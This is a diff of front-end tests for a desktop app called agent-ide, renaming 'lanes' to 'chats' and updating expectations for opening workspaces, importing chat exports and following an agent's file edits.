+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
     await pick(EXPORT);
     fireEvent.change(await screen.findByLabelText('Conversation'), { target: { value: '0' } });
     const task = screen.getByLabelText('Task') as HTMLTextAreaElement;
@@ -1096,13 +1188,13 @@ describe('a chat from an app', () => {
     expect(screen.getByText('Write what to do now at the top, above the chat.')).toBeTruthy();
     fireEvent.change(task, { target: { value: `add examples${task.value}` } });
     fireEvent.click(screen.getByRole('button', { name: 'Start' }));
-    expect(api.startRun).toHaveBeenCalledExactlyOnceWith(expect.objectContaining({ prompt: expect.stringMatching(/^add examples\n\n---\nFor context, /) }));
+    expect(api.send).toHaveBeenCalledExactlyOnceWith(expect.stringMatching(/^add examples\n\n---\nFor context, /));
   });
 
   it('says why a file cannot be read', async () => {
     const { api } = fakeApi();
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
     await pick('{}');
     expect(await screen.findByText(/this is not a ChatGPT or Claude export/)).toBeTruthy();
   });
@@ -1122,7 +1214,7 @@ describe('the start screen', () => {
     window.dropped = { pathOf: (file) => `/work/${file.name}` };
     render(<App api={api} />);
     fireEvent.drop(document.querySelector('.welcome') as HTMLElement, { dataTransfer: { files: [new File([], 'dragged')] } });
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.inspect).toHaveBeenCalledExactlyOnceWith('/work/dragged');
   });
 
@@ -1131,7 +1223,7 @@ describe('the start screen', () => {
     api.recent.mockResolvedValue(['/work/alpha', 'ssh://box/srv/app']);
     render(<App api={api} />);
     fireEvent.click(await screen.findByRole('button', { name: /alpha/ }));
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.inspect).toHaveBeenCalledExactlyOnceWith('/work/alpha');
     expect(api.open).toHaveBeenCalledExactlyOnceWith('/work/alpha');
   });
@@ -1142,7 +1234,7 @@ describe('the start screen', () => {
     fireEvent.click(screen.getByRole('button', { name: 'Clone repository' }));
     fireEvent.change(screen.getByLabelText('Repository'), { target: { value: 'owner/name' } });
     fireEvent.click(screen.getByRole('button', { name: 'Clone' }));
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.clone).toHaveBeenCalledExactlyOnceWith('owner/name');
     expect(api.open).toHaveBeenCalledExactlyOnceWith('/work/cloned');
   });
@@ -1156,7 +1248,7 @@ describe('the start screen', () => {
     fireEvent.change(screen.getByLabelText('Server'), { target: { value: 'me@box' } });
     fireEvent.change(screen.getByLabelText('Folder on the server'), { target: { value: '/srv/my repo' } });
     fireEvent.click(screen.getByRole('button', { name: 'Connect' }));
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.inspect).toHaveBeenCalledExactlyOnceWith('ssh://me@box/srv/my%20repo');
   });
 
@@ -1172,7 +1264,7 @@ describe('the start screen', () => {
     expect(api.initialise).not.toHaveBeenCalled();
     fireEvent.click(within(start).getByRole('button', { name: 'Open' }));
 
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.initialise).toHaveBeenCalledExactlyOnceWith('/work/new');
     expect(api.open).toHaveBeenCalledExactlyOnceWith('/work/new', 'fp-new');
   });
@@ -1182,7 +1274,7 @@ describe('the start screen', () => {
     api.inspect.mockResolvedValueOnce({ workspace: '/work/plain', root: '/work/plain', git: true, config: false, check: 'true' });
     render(<App api={api} />);
     openFolder();
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.open).toHaveBeenCalledExactlyOnceWith('/work/plain');
     expect(api.initialise).not.toHaveBeenCalled();
   });
@@ -1209,7 +1301,7 @@ describe('moving between folders', () => {
     await menu({ action: 'openRecent', workspace: '/work/other' });
     expect(api.closeWorkspace).not.toHaveBeenCalled();
     await menu({ action: 'openRecent', workspace: '/work/other' });
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     expect(api.closeWorkspace).toHaveBeenCalledOnce();
     expect(api.inspect).toHaveBeenLastCalledWith('/work/other');
     expect(document.title).toBe('other — agent-ide');
@@ -1258,7 +1350,7 @@ describe('a lane summary', () => {
     const { api } = fakeApi([lane('a1')]);
     api.review.mockResolvedValue([{ path: 'hello.txt', status: 'A', patch: '+hi' }]);
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     fireEvent.click(await screen.findByRole('button', { name: 'Summarize' }));
     expect(api.summarize).toHaveBeenCalledExactlyOnceWith('a1');
     expect(await screen.findByText('Adds a greeting file.')).toBeTruthy();
@@ -1273,7 +1365,7 @@ describe('notes for the agent', () => {
     api.tree.mockResolvedValue([{ path: 'a.txt', change: 'M' }]);
     api.readFile.mockResolvedValue(read);
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     fireEvent.click(screen.getByRole('button', { name: 'Explorer' }));
     fireEvent.click(await screen.findByRole('button', { name: /a\.txt/ }));
     await screen.findByRole('button', { name: 'Note on line 1' });
@@ -1337,7 +1429,7 @@ describe('the panels of a workspace', () => {
     api.tree.mockResolvedValue([{ path: 'a.txt' }]);
     api.readFile.mockResolvedValue({ text: 'one\n', sha: 's', truncated: false });
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     await screen.findByRole('complementary', { name: 'Changes' });
 
     fireEvent.click(screen.getByRole('button', { name: 'Explorer' }));
@@ -1355,7 +1447,7 @@ describe('following the agent', () => {
     const { api, emit } = fakeApi([lane('a1', { state: 'running' })]);
     api.readFile.mockResolvedValue({ text: 'hi\n', sha: 's', truncated: false });
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     const working = (path: string) => lane('a1', { state: 'running', log: [{ type: 'tool', id: path, title: `edit ${path}`, status: 'running', path }] });
 
     emit(working('quiet.ts'));
